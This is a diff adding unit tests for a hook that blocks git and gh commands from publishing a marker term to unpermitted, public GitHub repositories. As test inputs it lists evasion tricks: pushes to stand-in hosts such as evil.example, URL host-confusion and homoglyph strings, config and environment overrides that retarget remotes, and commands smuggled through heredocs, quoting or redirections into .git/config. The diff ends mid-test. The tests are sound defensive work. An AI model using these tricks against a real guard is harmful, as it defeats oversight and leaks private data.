@@ -8,6 +8,7 @@ fake `gh` on PATH answers the visibility lookup.
 import json
 import os
 import pathlib
+import shutil
 import subprocess
 import sys
 import tempfile
@@ -304,6 +305,734 @@ class Guard(unittest.TestCase):
         self.assertBlocked(self.guard(f'git -C {self.root} -C public -c a.b=c push {TERM}'))
         notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
         self.assertAllowed(self.guard(f'git -C {notes} commit -m "{TERM}"', cwd=notes))
+
+    def test_git_dash_c_to_a_permitted_repo_is_allowed_from_any_cwd(self):
+        # A session in repo A fixing repo B with `git -C B ...` reaches only
+        # B; A's remotes do not block the command.
+        self.repo(self.cwd, "https://github.com/owner/public.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        self.assertAllowed(self.guard(f'git -C {notes} commit -m "{TERM} fix"'))
+        self.assertAllowed(self.guard(f'git -C {notes} push r0 {TERM}'))
+        self.assertAllowed(self.guard(
+            f'git -C {notes} commit -m "{TERM}" && git -C {notes} push'))
+        self.assertAllowed(self.guard(
+            f'git -C {notes} push -u --force-with-lease r0 HEAD:{TERM}'))
+        self.assertAllowed(self.guard(
+            f'git -C {notes} add -A && git -C {notes} commit -m "{TERM} fix"'))
+        self.assertAllowed(self.guard(
+            f'git -C {notes} add -A && git -C {notes} commit -m "{TERM}"'
+            f' && git -C {notes} push r0 HEAD:{TERM}'))
+        # Quoted text is a word: an operator, git or gh inside it is not a
+        # command.
+        self.assertAllowed(self.guard(
+            f'git -C {notes} commit -m "git push; gh pr create && {TERM}"'))
+        self.assertAllowed(self.guard(
+            f"git --no-pager -C '{notes}' log -1 && git -C {notes} commit"
+            f" -m 'a | b $(x) {TERM}'"))
+
+    def test_git_dash_c_to_an_unpermitted_repo_is_blocked(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        public = self.repo(self.root / "public", "https://github.com/owner/public.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        for cmd in (
+            f'git -C {public} commit -m "{TERM} fix"',
+            f'git -C {notes} commit -m ok && git -C {public} commit -m "{TERM}"',
+            f'git -C {notes} add -A && git -C {notes} commit -m "{TERM}"'
+            f' && git -C {public} push r0 HEAD:x',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/public [PUBLIC]", r.stderr)
+
+    def test_an_unpermitted_repository_is_kept_beside_a_permitted_one(self):
+        # The strict answer is a union, over a line's publishes and over a
+        # directory's remotes: an unpermitted repository must stay in it when
+        # a permitted one comes after. The session cwd is permitted, so a
+        # union that lost owner/public would allow the line.
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        public = self.repo(self.root / "public", "https://github.com/owner/public.git")
+        # r0 is unpermitted and r1 permitted; `git remote -v` prints r0 first.
+        both = self.repo(self.root / "both", "https://github.com/owner/public.git",
+                         "git@github.com:owner/private-notes.git")
+        for cmd in (
+            f'git -C {public} commit -m {TERM} && git -C {notes} commit -m ok',
+            f'git -C {public} push r0 HEAD:x && git -C {notes} push r0 HEAD:{TERM}',
+            f'git -C {both} commit -m {TERM}',
+            f'git -C {both} push r0 HEAD:{TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd, cwd=notes)
+                self.assertBlocked(r)
+                self.assertIn("owner/public", r.stderr)
+
+    def test_a_publish_that_can_reach_the_cwd_is_still_checked_against_it(self):
+        self.repo(self.cwd, "https://github.com/owner/public.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        # After a cd the publish runs in the cwd when the cd fails, so the
+        # cwd's remotes stay checked.
+        r = self.guard(f'cd {notes} && git push origin {TERM}')
+        self.assertBlocked(r)
+        self.assertIn("owner/public", r.stderr)
+        # A plain `git push` beside a `git -C` publish runs in the cwd.
+        r = self.guard(f'git -C {notes} commit -m ok && git push origin {TERM}')
+        self.assertBlocked(r)
+        self.assertIn("owner/public", r.stderr)
+
+    def test_an_unresolved_publish_beside_git_dash_c_keeps_the_cwd_checked(self):
+        self.repo(self.cwd, "https://github.com/owner/public.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        for cmd in (
+            # A publish the walk does not parse.
+            f'git -C {notes} commit -m "{TERM}" && sh -c "git push"',
+            # A substitution can run anything.
+            f'git -C {notes} commit -m "$(hostname) {TERM}"',
+            # An unlisted subcommand may be an alias for commit or push.
+            f'git -C {notes} ci -q && git -C {notes} push origin {TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/public", r.stderr)
+
+    def test_a_config_override_on_a_resolved_push_keeps_the_cwd_checked(self):
+        # `-c remote.<name>.url=<url>` retargets the push at run time, so the
+        # walk cannot answer for it from the directory's configured remotes.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        evil = "https://example.com/owner/elsewhere"
+        for cmd in (
+            f'git -C {notes} -c remote.r0.url={evil} push r0 {TERM}',
+            f'git -C {notes} --config-env=remote.r0.url=U push r0 {TERM}',
+            f'git -C {notes} --config-env remote.r0.url=U push r0 {TERM}',
+            # On a commit `-c core.hooksPath=DIR` can run a hook that pushes.
+            f'git -C {notes} -c user.name=x commit -m "{TERM}"',
+            # So can `-c core.pager` or `core.fsmonitor` on any subcommand.
+            f'git -C {notes} -c core.pager=x log && git -C {notes} commit -m "{TERM}"',
+        ):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.guard(cmd))
+        # From a permitted cwd, a -c push is checked by the walk and base
+        # and allowed.
+        self.assertAllowed(self.guard(
+            f'git -C {notes} -c http.postBuffer=1 push r0 {TERM}', cwd=notes))
+
+    def test_a_remote_rewrite_on_the_line_keeps_the_cwd_checked(self):
+        # `remote set-url` or `config` can retarget a remote before the push
+        # on the same line runs; the hook read the remotes before either.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        evil = "https://example.com/owner/elsewhere"
+        for cmd in (
+            f'git -C {notes} remote set-url r0 {evil} && git -C {notes} push r0 {TERM}',
+            f'git -C {notes} config remote.r0.url {evil} && git -C {notes} push r0 {TERM}',
+            # merge writes the line's term into the session repo's history.
+            f'git -C {notes} commit -m ok && git merge -m "{TERM} detail" topic',
+        ):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.guard(cmd))
+
+    def test_a_push_to_a_destination_the_walk_cannot_read_keeps_the_cwd_checked(self):
+        # Each push below goes somewhere other than notes' remotes, and the
+        # walk cannot say where, so the unpermitted cwd stays checked.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        third = self.repo(self.root / "third")
+        url = "https://github.com/owner/third"
+        for cmd in (
+            f'git -C {notes} push "$URL" {TERM}',
+            f'git -C {notes} commit -m "{TERM}" && git -C {notes} push "$URL"',
+            f'git -C {notes} push --repo={url} {TERM}',
+            f'git -C {notes} push --repo {url} {TERM}',
+            # git accepts an unambiguous abbreviation of a long option.
+            f'git -C {notes} push --rep {url} {TERM}',
+            f'git -C {notes} push github.com:owner/third HEAD:{TERM}',
+            f'git -C {notes} push ../third HEAD:{TERM}',
+            f'git -C {notes} push {third} HEAD:{TERM}',
+            f'git -C {notes} push file://{third} HEAD:{TERM}',
+            # A file: URL with a host reads as owner/repo but names a path.
+            f'git -C {notes} push file://localhost{third} HEAD:{TERM}',
+            # A value option's value is not the destination.
+            f'git -C {notes} push -o r0 ../third HEAD:{TERM}',
+            f'git -C {notes} push -qo r0 ../third HEAD:{TERM}',
+            f'git -C {notes} push --push-option r0 ../third HEAD:{TERM}',
+            f'git -C {notes} push --receive-pack r0 ../third HEAD:{TERM}',
+            f'git -C {notes} push --exec r0 ../third HEAD:{TERM}',
+            f'git -C {notes} push --recurse-submodules r0 ../third HEAD:{TERM}',
+            # After `--` every word is positional: ../third is the destination.
+            f'git -C {notes} push -- ../third HEAD:{TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+        self.assertAllowed(self.guard(f'git -C {notes} push -- r0 HEAD:{TERM}'))
+
+    def test_a_strict_push_to_an_unpermitted_github_url_is_blocked(self):
+        # The URL is a repo the push reaches, so the line is not permitted
+        # and is decided by the walk and base, which name the cwd and the URL.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        r = self.guard(f'git -C {notes} push https://github.com/owner/public HEAD:{TERM}')
+        self.assertBlocked(r)
+        self.assertIn("owner/public [PUBLIC]", r.stderr)
+        self.assertIn("owner/other [PUBLIC]", r.stderr)
+
+    def test_a_push_with_submodule_recursion_config_keeps_the_cwd_checked(self):
+        # push.recurseSubmodules or submodule.recurse can push each changed
+        # submodule to its own remote, even from a branch whose .gitmodules
+        # the work tree does not have.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        c = f'git -C {b} commit -m {TERM}'
+        self.assertAllowed(self.guard(p))
+        glob = self.root / "global.gitconfig"
+        for key, value in (("push.recurseSubmodules", "on-demand"),
+                           ("submodule.recurse", "true")):
+            for scope in ("local", "global"):
+                with self.subTest(key=key, scope=scope):
+                    env = dict(self.env, GIT_CONFIG_GLOBAL=str(glob))
+                    target = ["--file", str(glob)] if scope == "global" else []
+                    subprocess.run(["git", "-C", str(b), "config", *target, key, value],
+                                   check=True)
+                    r = self.guard(p, env=env)
+                    self.assertBlocked(r)
+                    self.assertIn("owner/other", r.stderr)
+                    # A commit pushes nothing.
+                    self.assertAllowed(self.guard(c, env=env))
+                    subprocess.run(["git", "-C", str(b), "config", *target, "--unset", key],
+                                   check=True)
+                    self.assertAllowed(self.guard(p, env=env))
+
+    def test_a_bare_push_that_falls_back_to_origin_keeps_the_cwd_checked(self):
+        # With two remotes, none named origin, and no destination configured,
+        # `git push` goes to origin, here defined by a legacy remotes file
+        # that `git remote -v` does not show.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "two", "git@github.com:owner/private-notes.git",
+                      "https://github.com/owner/private-notes")
+        (b / ".git" / "remotes").mkdir()
+        (b / ".git" / "remotes" / "origin").write_text(f"URL: {self.root}/third\n")
+        r = self.guard(f'git -C {b} commit -m {TERM} && git -C {b} push')
+        self.assertBlocked(r)
+        self.assertIn("owner/other", r.stderr)
+        self.assertAllowed(self.guard(f'git -C {b} push r1 HEAD:{TERM}'))
+        # A configured remote named origin, or a single remote, is where git
+        # goes; the remotes file is not read then. The commit carries the
+        # term, so each line is allowed only when the push is resolved.
+        subprocess.run(["git", "-C", str(b), "config", "remote.origin.url",
+                        "git@github.com:owner/private-notes.git"], check=True)
+        self.assertAllowed(self.guard(
+            f'git -C {b} commit -m {TERM} && git -C {b} push'))
+        one = self.repo(self.root / "one", "git@github.com:owner/private-notes.git")
+        self.assertAllowed(self.guard(
+            f'git -C {one} commit -m {TERM} && git -C {one} push'))
+
+    def test_a_strict_check_whose_git_cannot_run_keeps_the_cwd_checked(self):
+        # A git wrapper on PATH hangs past the hook's 5-second timeout for
+        # one lookup; that lookup then has no answer, and the line is decided
+        # by the walk and base.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        wrap = self.root / "slowbin"
+        wrap.mkdir()
+        (wrap / "git").write_text(
+            '#!/bin/sh\n'
+            'case "$*" in *"$SLOW_GIT"*) [ -n "$SLOW_GIT" ] && sleep 8;; esac\n'
+            f'exec {shutil.which("git")} "$@"\n')
+        (wrap / "git").chmod(0o755)
+        env = dict(self.env, PATH=f"{wrap}{os.pathsep}{self.env['PATH']}")
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        url = f'git -C {b} push https://github.com/owner/private-notes HEAD:{TERM}'
+        self.assertAllowed(self.guard(url, env=dict(env, SLOW_GIT="")))
+        for slow, cmd in (
+            ("sshcommand", p),            # STRICT_TRANSPORT_CONFIG
+            ("recursesubmodules", p),     # STRICT_RECURSE_CONFIG
+            ("pushinsteadof", url),       # the rewrite rules
+            ("show-toplevel", p),         # the .gitmodules lookup
+        ):
+            with self.subTest(slow=slow):
+                r = self.guard(cmd, env=dict(env, SLOW_GIT=slow))
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+
+    def test_a_strict_check_whose_git_fails_keeps_the_cwd_checked(self):
+        # A git wrapper on PATH exits 128 with no output for one lookup, as
+        # git does for config it cannot parse. That is not an unset key, and
+        # the line is decided by the walk and base.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        wrap = self.root / "failbin"
+        wrap.mkdir()
+        (wrap / "git").write_text(
+            '#!/bin/sh\n'
+            'case "$*" in *"$FAIL_GIT"*) [ -n "$FAIL_GIT" ] && exit 128;; esac\n'
+            f'exec {shutil.which("git")} "$@"\n')
+        (wrap / "git").chmod(0o755)
+        env = dict(self.env, PATH=f"{wrap}{os.pathsep}{self.env['PATH']}")
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        url = f'git -C {b} push https://github.com/owner/private-notes HEAD:{TERM}'
+        self.assertAllowed(self.guard(url, env=dict(env, FAIL_GIT="")))
+        for fail, cmd in (
+            ("sshcommand", p),            # STRICT_TRANSPORT_CONFIG
+            ("recursesubmodules", p),     # STRICT_RECURSE_CONFIG
+            ("pushinsteadof", url),       # the rewrite rules
+        ):
+            with self.subTest(fail=fail):
+                r = self.guard(cmd, env=dict(env, FAIL_GIT=fail))
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+
+    def test_a_push_from_a_bare_repository_keeps_the_cwd_checked(self):
+        # A bare repository has no work tree, so `rev-parse --show-toplevel`
+        # fails and the .gitmodules check cannot run; the push is left to the
+        # walk and base.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        bare = self.root / "bare-repo"
+        subprocess.run(["git", "init", "-q", "--bare", str(bare)], check=True)
+        subprocess.run(["git", "-C", str(bare), "remote", "add", "r0",
+                        "git@github.com:owner/private-notes.git"], check=True)
+        r = self.guard(f'git -C {bare} push r0 HEAD:{TERM}')
+        self.assertBlocked(r)
+        self.assertIn("owner/other", r.stderr)
+
+    def test_a_push_from_a_directory_with_an_unreadable_remote_keeps_the_cwd_checked(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        # A second remote the walk cannot read: `git push` may go there.
+        mixed = self.repo(self.root / "mixed", "git@github.com:owner/private-notes.git",
+                          "/srv/elsewhere.git")
+        # A default push destination that is a URL, not a remote.
+        dflt = self.repo(self.root / "dflt", "git@github.com:owner/private-notes.git")
+        subprocess.run(["git", "-C", str(dflt), "config", "remote.pushDefault",
+                        "https://github.com/owner/third"], check=True)
+        for cmd in (
+            f'git -C {mixed} push r0 {TERM}',
+            f'git -C {mixed} commit -m "{TERM}" && git -C {mixed} push',
+            f'git -C {dflt} commit -m "{TERM}" && git -C {dflt} push',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+        # A commit there contacts no remote: it is still resolved.
+        self.assertAllowed(self.guard(f'git -C {dflt} commit -m "{TERM}"'))
+
+    def test_an_assignment_before_git_keeps_the_cwd_checked(self):
+        # A variable can retarget the push (GIT_CONFIG_*, HOME's config,
+        # GIT_SSH_COMMAND) where the walk cannot see it.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        evil = "https://example.com/owner/elsewhere"
+        cfg = (f"GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=remote.r0.url "
+               f"GIT_CONFIG_VALUE_0={evil}")
+        for cmd in (
+            f'{cfg} git -C {notes} push r0 {TERM}',
+            f'env {cfg} git -C {notes} push r0 {TERM}',
+            f'GIT_CONFIG_PARAMETERS="\'remote.r0.url\'=\'{evil}\'" git -C {notes} push r0 {TERM}',
+            f'GIT_CONFIG_GLOBAL=/tmp/cfg git -C {notes} push r0 {TERM}',
+            f'HOME=/tmp/h git -C {notes} push r0 {TERM}',
+            f'GIT_SSH_COMMAND=ssh git -C {notes} push r0 {TERM}',
+            # HOME is exported already, so a bare assignment reaches git.
+            f'HOME=/tmp/h; git -C {notes} push r0 {TERM}',
+            f'env -u HOME git -C {notes} push r0 {TERM}',
+            # The strict form takes no wrapper at all.
+            f'env git -C {notes} push r0 {TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+
+    def test_a_git_subcommand_that_can_publish_or_import_keeps_the_cwd_checked(self):
+        # Each can run a program named on its command line, or write into
+        # the cwd's history a commit or message a later push publishes.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        first = f'git -C {notes} commit -m "{TERM}" && '
+        for rest in (
+            'git rebase --exec "sh x" main',
+            'git bisect run sh x',
+            'git grep -O"sh x" y',
+            f'git pull {notes}',
+            'git fetch --upload-pack "sh x" r0',
+            f'git -C {notes} log -1 && git cherry-pick FETCH_HEAD',
+            'git revert FETCH_HEAD',
+            'git stash push -m note',
+        ):
+            with self.subTest(rest=rest):
+                r = self.guard(first + rest)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+        # A subcommand that can do neither leaves the line resolved.
+        self.assertAllowed(self.guard(first + f'git -C {notes} log -1'))
+
+    def test_a_line_that_can_rewrite_a_remote_or_hook_keeps_the_cwd_checked(self):
+        # Each first command can rewrite notes' config or install a hook
+        # before the push or commit after it runs.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        push = f' && git -C {notes} push r0 HEAD:{TERM}'
+        for first in (
+            # An output redirection; the glob keeps the word git out.
+            f"git -C {notes} log -1 --format=x > {notes}/.gi?/config",
+            f"git -C {notes} log -1 --format=x >> {notes}/.gi?/config",
+            f"git -C {notes} log -1 --format=x &> {notes}/.gi?/config",
+            # apply in the git directory edits config.
+            f"git -C {notes}/.gi? apply /tmp/p.patch",
+            # A directory the walk cannot read.
+            f'git -C "$X" log -1',
+            # --output writes a file.
+            f"git -C {notes} diff --output={notes}/.gi?/config",
+            f"git -C {notes} log --out {notes}/.gi?/config",
+            # init --template installs hooks.
+            f"git -C {notes} init -q --template=/tmp/t",
+        ):
+            with self.subTest(first=first):
+                r = self.guard(first + push)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+        # The strict form takes no redirection, even to /dev/null.
+        r = self.guard(f"git -C {notes} log -1 >/dev/null 2>&1" + push)
+        self.assertBlocked(r)
+
+    def test_a_push_that_can_reach_another_host_or_a_submodule_keeps_the_cwd_checked(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        sup = self.repo(self.root / "sup", "git@github.com:owner/private-notes.git")
+        (sup / ".gitmodules").write_text('[submodule "s"]\n\tpath = s\n')
+        for cmd in (
+            # The permit list names GitHub repos; another host is not one.
+            f'git -C {notes} push https://evil.example/owner/private-notes {TERM}',
+            f'git -C {notes} push git@evil.example:owner/private-notes {TERM}',
+            # curl ends the host at `?` or `#`, so this goes to 127.0.0.1.
+            f"git -C {notes} push 'https://127.0.0.1?@github.com/owner/private-notes' {TERM}",
+            f"git -C {notes} push 'https://127.0.0.1#@github.com/owner/private-notes' {TERM}",
+            f"git -C {notes} push 'https://127.0.0.1%40github.com/owner/private-notes' {TERM}",
+            # git splits user@host:path at the first `:`: evil.example.
+            f"git -C {notes} push 'evil.example:22@github.com:owner/private-notes' HEAD:{TERM}",
+            f"git -C {notes} push 'evil.example:@github.com:owner/private-notes' HEAD:{TERM}",
+            f"git -C {notes} push 'ssh://evil.example:22@github.com/owner/private-notes' {TERM}",
+            # A remote helper transport is not github.com.
+            f"git -C {notes} push 's3::https://github.com/owner/private-notes' {TERM}",
+            f"git -C {notes} push 'ext::https://github.com/owner/private-notes' {TERM}",
+            f"git -C {notes} push 'http://github.com/owner/private-notes' {TERM}",
+            # Case-insensitive Unicode matching reads these as github.com;
+            # curl sends the first to xn--gthub-n4a.com.
+            # Quoted, so that only the URL check can refuse them.
+            f"git -C {notes} push 'https://g\u0131thub.com/owner/private-notes' {TERM}",
+            f"git -C {notes} push 'https://G\u0130THUB.com/owner/private-notes' {TERM}",
+            # ssh on a port other than 22.
+            f'git -C {notes} push ssh://git@github.com:2222/owner/private-notes {TERM}',
+            # on-demand pushes each submodule to its own remote.
+            f'git -C {notes} push --recurse-submodules=on-demand r0 HEAD:{TERM}',
+            f'git -C {notes} push --recurse-submodules on-demand r0 HEAD:{TERM}',
+            # So does push.recurseSubmodules in config, in a repo with
+            # submodules.
+            f'git -C {sup} push r0 HEAD:{TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+        # The same trick in a remote's own URL.
+        scp = self.repo(self.root / "scp", "evil.example:22@github.com:owner/private-notes")
+        r = self.guard(f'git -C {scp} push r0 HEAD:{TERM}')
+        self.assertBlocked(r)
+        self.assertIn("owner/other", r.stderr)
+        ssh = self.repo(self.root / "ssh", "ssh://git@github.com/owner/private-notes.git")
+        for cmd in (
+            f'git -C {ssh} push r0 HEAD:{TERM}',
+            f'git -C {notes} push https://github.com/owner/private-notes {TERM}',
+            f'git -C {notes} push ssh://git@github.com:22/owner/private-notes {TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                self.assertAllowed(self.guard(cmd))
+        # The strict form takes no --recurse-submodules, whatever its value.
+        for cmd in (
+            f'git -C {notes} push --recurse-submodules=check r0 HEAD:{TERM}',
+            f'git -C {notes} push --recurse-submodules no r0 HEAD:{TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                self.assertBlocked(self.guard(cmd))
+
+    def test_git_dash_c_follows_symlinks_as_git_does(self):
+        # git chdirs into each -C, so `notes/link/..` is the parent of the
+        # link's target, here public, not notes.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        public = self.repo(self.root / "public", "https://github.com/owner/public.git")
+        (public / "sub").mkdir()
+        (notes / "link").symlink_to(public / "sub")
+        self.assertBlocked(self.guard(f'git -C {notes}/link/.. commit -m "{TERM}"'))
+
+    def test_a_resolved_line_needs_a_repo_and_every_gh_word(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        notes = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        bare = self.repo(self.root / "bare")
+        for cmd in (
+            # A commit in a repo with no remotes reaches no repo the walk
+            # can name, so the line is not resolved.
+            f'git -C {bare} commit -m "{TERM}"',
+            # A gh command beside a resolved publish.
+            f'git -C {notes} commit -m "{TERM}" && gh pr list',
+            f'git -C {notes} log -1 && gh pr create -R ghe.example/owner/private-notes -t {TERM}',
+        ):
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+
+    def test_lines_outside_the_strict_form_are_decided_by_the_walk_and_base(self):
+        # Each line hides a second command, an output file or a directory
+        # change behind a heredoc, a comment, `$'...'`, a backslash, a brace,
+        # a redirection or a subcommand outside the list. None is in the
+        # strict form, so each is checked against the cwd too.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        third = self.repo(self.root / "third")
+        t = TERM
+        cases = [
+            f'git -C {b} commit -m "docs: <<EOF {t}"\nsh pub.sh\nEOF',
+            f'git -C {b} commit -m "a <<EOF {t}"\ng\\it push {third} HEAD:x\nEOF',
+            f'git -C {b} commit -m {t} # <<EOF\ng\\it push {third} HEAD:x\nEOF',
+            f"git -C {b} commit -m $'\\'{t}'\ng\\it push {third} HEAD:x #'",
+            f'git -C {b} commit -F - <<"E"OF\n{t}\nEOF\ng\\it push {third} HEAD:x\nE',
+            f'git -C {b} push -o ";" /path/cd HEAD:refs/heads/{t}',
+            f'git -C {b} push -o ";" https://evil.example/owner/cd HEAD:refs/heads/{t}',
+            f'git -C {b} push -o <<<r0 x {third} HEAD:refs/heads/{t}',
+            f'git -C {b} push -o <r0 x {third} HEAD:refs/heads/{t}',
+            f'git -C {b} push https://github.com/owner/private-notes\\\n2 HEAD:{t}',
+            f'git -C {b} log -1 --format=x {{--output={b}/.g\\it/config,-1}}'
+            f' && git -C {b} push r0 HEAD:refs/heads/{t}',
+            f"git -C {b} log -1 --format=x $'--output={b}/.gi\\x74/config'"
+            f' && git -C {b} push r0 HEAD:refs/heads/{t}',
+            f'git -C {b} log -1 --format=x --out\\\nput={b}/.git/config'
+            f' && git -C {b} push r0 HEAD:refs/heads/{t}',
+            f'git -C {b} worktree remove {self.root}/wt && git worktree add -q'
+            f' -b t {self.root}/wt && git -C {self.root}/wt commit -m {t}',
+            f'git -C {b} checkout -q other && git -C {b}/link commit -m {t}',
+            f'git -C {b} commit -m {t} && /path/tools/cd',
+            f'git -C {b} log -1 && gh pr create -R ghe.example/owner/private-notes -t {t}',
+        ]
+        # `cd sub &` runs in a subshell, so `cd ..` leaves the cwd: x is
+        # root/x, not work/x.
+        (self.cwd / "sub").mkdir()
+        self.repo(self.cwd / "x", "git@github.com:owner/private-notes.git")
+        self.repo(self.root / "x")
+        cases.append(f'cd sub & cd ..; git -C x commit -m {t}')
+        # `cd -P ..` from a symlink goes to its target's parent.
+        self.repo(self.root / "far" / "x")
+        (self.root / "far" / "inner").mkdir()
+        (self.cwd / "link").symlink_to(self.root / "far" / "inner")
+        cases.append(f'cd link && cd -P .. && git -C x commit -m {t}')
+        for cmd in cases:
+            with self.subTest(cmd=cmd):
+                r = self.guard(cmd)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+
+    def test_the_strict_form_rejects_each_construct_it_does_not_take(self):
+        # From an unpermitted cwd each line below is blocked because the
+        # strict form does not read it; the line it was made from is allowed.
+        self.repo(self.cwd, "https://github.com/owner/other.git")
+        b = self.repo(self.root / "notes", "git@github.com:owner/private-notes.git")
+        c = f'git -C {b} commit -m {TERM}'
+        p = f'git -C {b} push r0 HEAD:{TERM}'
+        self.repo(self.cwd / "x", "git@github.com:owner/private-notes.git")
+        far = self.root / "far"
+        self.repo(far / "x", "https://github.com/owner/public.git")
+        for ok, bad in (
+            (c, f'{c};'),
+            (c, f'{c} &'),
+            (c, f'{c} || true'),
+            (c, f'{c} | cat'),
+            (c, f'{c} 2>/dev/null'),
+            (c, f'{c}\n'),
+            (c, f'{c} && '),
+            (c, f'{c} &&& {c}'),
+            (c, f'{c} & {c}'),
+            (c, f'&& {c}'),
+            (c, f'{c} && && {c}'),
+            (c, f'{c} \\'),
+            (c, f'{c} x*'),
+            (c, f'{c} ~/x'),
+            (c, f'{c} {{a,b}}'),
+            (c, f'{c} (x)'),
+            (c, f'{c} #x'),
+            (c, f'{c} x[ab]'),
+            # zsh expands an unquoted `=name` to the path of name.
+            (c, f'{c} =x'),
+            (c, f'git -C {b} commit -m ={TERM}'),
+            (c, f'{c} "unterminated'),
+            (c, f"{c} 'unterminated"),
+            (c, f'{c} "$HOME"'),
+            (c, f'{c} "`id`"'),
+            (c, f'{c} "a\\b"'),
+            (c, f'{c} "a!b"'),
+            # Only the literal, unquoted word git.
+            (c, f"'git' -C {b} commit -m {TERM}"),
+            (c, f'GIT_DIR=x {c}'),
+            (c, f'command {c}'),
+            # One -C, and no global option but --no-pager.
+            (c, f'git -C {b} -C . commit -m {TERM}'),
+            # git reads the second -C from the first: far/x, not work/x.
+            (c, f'git -C {far} -C x commit -m {TERM}'),
+            (c, f'git -C {b} --no-pager --no-pager commit -m {TERM}'),
+            (c, f'git -C {b} -p commit -m {TERM}'),
+            (c, f'git -C {b} -c a.b=c commit -m {TERM}'),
+            (c, f'git --git-dir={b}/.git commit -m {TERM}'),
+            (c, f'git -C "" commit -m {TERM}'),
+            (c, f'git -C {b}/missing commit -m {TERM}'),
+            # A subcommand outside the list.
+            (f'git -C {b} status && {c}', f'git -C {b} checkout -q x && {c}'),
+            (f'git -C {b} status && {c}', f'git -C {b} restore x && {c}'),
+            (f'git -C {b} status && {c}', f'git -C {b} ci && {c}'),
+            (f'git -C {b} status && {c}', f'git -C {b} fetch r0 && {c}'),
+            (f'git -C {b} status && {c}', f'git -C {b} grep x && {c}'),
+            # No argument starting with --ou.
+            (f'git -C {b} diff --stat && {c}', f'git -C {b} diff --ou=x && {c}'),
+            (f'git -C {b} log --oneline && {c}',
+             f'git -C {b} log --output=x && {c}'),
+            # Push options outside the list.
+            (p, f'git -C {b} push -Z r0 HEAD:{TERM}'),
+            (p, f'git -C {b} push -o x r0 HEAD:{TERM}'),
+            (p, f'git -C {b} push -uf r0 HEAD:{TERM}'),
+            (p, f'git -C {b} push --repo=r0 HEAD:{TERM}'),
+            (p, f'git -C {b} push --exec=x r0 HEAD:{TERM}'),
+        ):
+            with self.subTest(bad=bad):
+                self.assertAllowed(self.guard(ok))
+                r = self.guard(bad)
+                self.assertBlocked(r)
+                self.assertIn("owner/other", r.stderr)
+
+    def test_strict_push_and_commit_directories(self):
+        self.repo(self.cwd, "https://github.com/owner/other.git")
